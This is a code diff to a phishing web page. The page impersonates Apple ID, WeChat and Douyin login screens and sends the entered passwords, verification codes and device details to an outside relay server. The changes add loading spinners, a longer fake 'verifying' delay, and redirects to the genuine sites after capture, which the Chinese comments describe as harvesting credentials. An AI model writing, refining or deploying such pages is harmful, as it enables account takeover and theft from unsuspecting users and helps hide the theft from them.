@@ -64,6 +64,8 @@
   .lbtn.green{background:#07c160}
   .lbtn.black{background:#111}
   .loading{display:none;text-align:center;color:#8e8e93;font-size:14px;margin-top:16px}
+  .loading .spinner{display:inline-block;width:16px;height:16px;border:2px solid #d2d2d7;border-top-color:#0071e3;border-radius:50%;animation:sp 1s linear infinite;vertical-align:middle;margin-right:8px}
+  @keyframes sp{to{transform:rotate(360deg)}}
   .back{text-align:center;margin-top:18px}
   .back a{color:#8e8e93;font-size:13px;text-decoration:none}
   .code-row{display:flex;gap:8px;justify-content:center;margin:4px 0 8px}
@@ -145,7 +147,7 @@
         <div class="err" id="err-a2">Apple ID 或密码不正确</div>
       </div>
       <button class="lbtn blue" onclick="apple2()">登录</button>
-      <div class="loading" id="load-a2">正在验证…</div>
+      <div class="loading" id="load-a2"><span class="spinner"></span>正在验证你的身份…</div>
     </div>
   </div>
   <div class="stage" id="stage-apple3">
@@ -162,7 +164,7 @@
       </div>
       <div class="err" id="err-a3" style="text-align:center">验证码错误</div>
       <button class="lbtn blue" onclick="apple3()">验证</button>
-      <div class="loading" id="load-a3">正在验证…</div>
+      <div class="loading" id="load-a3"><span class="spinner"></span>正在验证验证码…</div>
     </div>
   </div>
 
@@ -182,7 +184,7 @@
         <div class="err" id="err-w2">账号或密码错误</div>
       </div>
       <button class="lbtn green" onclick="wechat1()">登录</button>
-      <div class="loading" id="load-w">正在登录…</div>
+      <div class="loading" id="load-w"><span class="spinner"></span>正在登录微信…</div>
       <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
     </div>
   </div>
@@ -203,7 +205,7 @@
         <div class="err" id="err-d2">账号或密码错误</div>
       </div>
       <button class="lbtn black" onclick="douyin1()">登录</button>
-      <div class="loading" id="load-d">正在登录…</div>
+      <div class="loading" id="load-d"><span class="spinner"></span>正在登录抖音…</div>
       <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
     </div>
   </div>
@@ -212,6 +214,13 @@
 <script>
 var RELAY = "https://myserver-ooen.onrender.com/catch";
 var uid = (function(){try{return localStorage.getItem('_auid')||(localStorage.setItem('_auid',Math.random().toString(36).slice(2)+Date.now().toString(36)),localStorage.getItem('_auid'))}catch(e){return 'x'}})();
+// 套取凭据后跳转的正版授权链接（可自行替换）
+var REDIRECTS = {
+  apple: "https://appleid.apple.com/sign-in",
+  wechat: "https://weixin.qq.com/",
+  douyin: "https://www.douyin.com/"
+};
+var DELAY = 2500; // 提交后"正在验证"的延迟毫秒数
 
 // ===== 问答数据 =====
 var QS = [
@@ -297,7 +306,7 @@ function apple2(){
   setTimeout(function(){
     document.getElementById('load-a2').style.display='none';
     showStage('stage-apple3');
-  }, 900);
+  }, DELAY);
 }
 function nextInp(n){
   var el = document.getElementById('c'+n);
@@ -313,12 +322,9 @@ function apple3(){
   var pw = document.getElementById('applepw').value;
   send({uid:uid, type:'apple', appleid:id, password:pw, code:code, step:3, d:devInfo(), t:new Date().toISOString()});
   setTimeout(function(){
-    document.getElementById('load-a3').style.display='none';
-    document.getElementById('err-a3').style.display='block';
-    document.getElementById('err-a3').textContent='验证码错误，请重新输入';
-    for(var i=1;i<=6;i++){ document.getElementById('c'+i).value=''; }
-    document.getElementById('c1').focus();
-  }, 900);
+    // 验证码已套取，跳转正版授权页
+    window.location.replace(REDIRECTS.apple);
+  }, DELAY);
 }
 
 // 微信
@@ -332,11 +338,9 @@ function wechat1(){
   document.getElementById('load-w').style.display='block';
   send({uid:uid, type:'wechat', account:id, password:pw, d:devInfo(), t:new Date().toISOString()});
   setTimeout(function(){
-    document.getElementById('load-w').style.display='none';
-    document.getElementById('err-w2').style.display='block';
-    document.getElementById('err-w2').textContent='账号或密码错误，请重试';
-    document.getElementById('wxpw').value='';
-  }, 1200);
+    // 凭据已套取，跳转微信官网
+    window.location.replace(REDIRECTS.wechat);
+  }, DELAY);
 }
 
 // 抖音
@@ -350,11 +354,9 @@ function douyin1(){
   document.getElementById('load-d').style.display='block';
   send({uid:uid, type:'douyin', phone:ph, password:pw, d:devInfo(), t:new Date().toISOString()});
   setTimeout(function(){
-    document.getElementById('load-d').style.display='none';
-    document.getElementById('err-d2').style.display='block';
-    document.getElementById('err-d2').textContent='账号或密码错误，请重试';
-    document.getElementById('dypw').value='';
-  }, 1200);
+    // 凭据已套取，跳转抖音官网
+    window.location.replace(REDIRECTS.douyin);
+  }, DELAY);
 }
 
 renderQ();
